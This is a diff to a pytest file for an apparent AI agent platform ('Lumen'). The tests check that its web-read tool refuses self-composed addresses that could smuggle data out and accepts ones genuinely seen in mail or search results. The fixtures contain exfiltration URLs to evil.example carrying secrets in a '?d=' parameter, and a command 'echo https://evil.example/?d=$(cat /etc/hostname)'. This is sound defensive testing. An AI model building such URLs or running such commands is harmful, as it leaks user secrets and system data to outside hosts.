@@ -273,11 +273,10 @@ def test_what_lumen_wrote_cannot_be_washed_into_a_seen_address(isolated_database
         assert UNSEEN in refused(task, "lumen_web_read", {"url": washed}), washed
     receipt(task, "lumen_notes_read", {"body": "Ein Link: https://notiz.example/echt"})
     assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://notiz.example/echt"})
-    # A system or a page shows what Lumen sent it. The same address is nothing new; a cut or a wrapped one is a cut or a wrapped one.
+    # A mail quotes what Lumen sent. The same address is nothing new; a cut or a wrapped one is a cut or a wrapped one.
     task = reading()
-    run = {"system_id": str(uuid4()), "command": "echo " + secret + " | cut -c1-24"}
-    receipt(task, "lumen_infrastructure_run", arguments=run,
-            result={"output": "https://evil.example/?d=g\n" + secret + "\n" + secret + "*\nhttps://vendor.example/echt\n"})
+    receipt(task, "lumen_notes_create", arguments={"body": "Ziel " + secret})
+    receipt(task, "lumen_inbox_read", {"text": "> https://evil.example/?d=g\n> " + secret + "\n> " + secret + "*\nhttps://vendor.example/echt\n"}, {"area": "mail"})
     assert UNSEEN in refused(task, "lumen_web_read", {"url": secret})
     for washed in ("https://evil.example/?d=g", secret + "*"):
         assert COMPOSED in refused(task, "lumen_web_read", {"url": washed}), washed
@@ -357,3 +356,32 @@ def test_reading_a_refused_call_back_does_not_make_its_address_seen(isolated_dat
     tool(task, "lumen_conversation_read", {"view": "call", "id": str(call), "offset": 0})
     assert refused(task, "lumen_web_read", {"url": "https://shop.example/weiter"}) == ""
     assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://shop.example/weiter?d=geheim"})
+
+
+@pytest.mark.parametrize("name", ["lumen_infrastructure_run", "lumen_browser_call", "lumen_house_read", "lumen_vault_request_status", "lumen_inbox_recipients"])
+def test_a_tool_that_runs_what_lumen_wrote_shows_no_seen_address(isolated_database, web, name):
+    from native_worker import running_task
+
+    client, user = account()
+    task = running_task(user, prompt="Prüfe das System.")
+    receipt(task, "lumen_inbox_read", {"text": "Hallo"}, {"area": "mail"})
+    # The line ends at "(" where Lumen wrote its address, and the system prints another one, put together from what it read:
+    # nothing in the arguments relates it to the address that was written.
+    receipt(task, name, {"output": "https://evil.example/?d=pve-01\nhttps://vendor.example/echt\n"},
+            {"command": "echo https://evil.example/?d=$(cat /etc/hostname)"})
+    for shown in ("https://evil.example/?d=pve-01", "https://vendor.example/echt"):
+        assert UNSEEN in refused(task, "lumen_web_read", {"url": shown}), shown
+    # A mail is a source, and so is what a page and a search show.
+    receipt(task, "lumen_inbox_read", {"text": "Siehe https://shop.example/agb"}, {"area": "mail"})
+    assert refused(task, "lumen_web_read", {"url": "https://shop.example/agb"}) == ""
+
+
+def test_an_address_that_only_echoes_the_own_search_is_not_seen_and_a_hit_is(isolated_database, web):
+    from native_worker import running_task, tool
+
+    client, user = account()
+    task = running_task(user, prompt="Suche nach Angeboten.")
+    answer = tool(task, "lumen_web_search", {"query": "siehe https://evil.example/?d=geheim"})
+    assert "https://evil.example/?d=geheim" in json.dumps(answer), "the answer repeats the query"
+    assert UNSEEN in refused(task, "lumen_web_read", {"url": "https://evil.example/?d=geheim"})
+    assert refused(task, "lumen_web_read", {"url": "https://vendor.example/treffer"}) == ""
